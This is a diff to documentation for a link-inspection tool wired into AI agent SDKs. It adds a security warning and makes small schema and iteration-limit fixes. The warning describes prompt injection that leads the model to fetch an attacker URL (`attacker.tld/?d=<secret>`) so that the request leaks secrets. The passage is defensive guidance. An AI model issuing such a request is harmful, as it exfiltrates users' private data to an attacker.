@@ -60,6 +60,8 @@ Check `ok` / `statusCode` before presenting a source card: HTML error pages (404
 
 The helper, description and JSON Schema above plug into any tool-calling SDK. Keep `url` the only input: never let the model set `allowPrivateIPs`, headers or cookies.
 
+`preview()` blocks private and internal addresses, not public ones. A prompt injection can still get the model to fetch `https://attacker.tld/?d=<secret>`, and the request itself leaks the data. If the agent holds secrets or private data, only fetch URLs the user supplied or your retrieval step returned, or an allowlist of hosts, or run model-chosen URLs through `checkLinks()` with `sources` and its default exfiltration guard ([below](#verify-links)) first.
+
 **Vercel AI SDK**
 
 ```ts
@@ -71,7 +73,7 @@ const { text } = await generateText({
 	tools: {
 		inspect_link: tool({
 			description: inspectLinkDescription,
-			inputSchema: jsonSchema<{ url: string }>(inspectLinkInput),
+			inputSchema: jsonSchema<{ url: string }>({ ...inspectLinkInput, required: ["url"] }),
 			execute: ({ url }) => inspectLink(url),
 		}),
 	},
@@ -91,6 +93,7 @@ const client = new Anthropic();
 const message = await client.beta.messages.toolRunner({
 	model: "claude-opus-5-5",
 	max_tokens: 16000,
+	max_iterations: 5,
 	tools: [
 		betaTool({
 			name: "inspect_link",
@@ -108,13 +111,13 @@ const message = await client.beta.messages.toolRunner({
 ```ts
 const tools = [
 	{
-		type: "function",
+		type: "function" as const,
 		name: "inspect_link",
 		description: inspectLinkDescription,
 		parameters: inspectLinkInput,
 		strict: true,
 	},
-] as const;
+];
 ```
 
 ## Wire into an MCP server [#mcp]
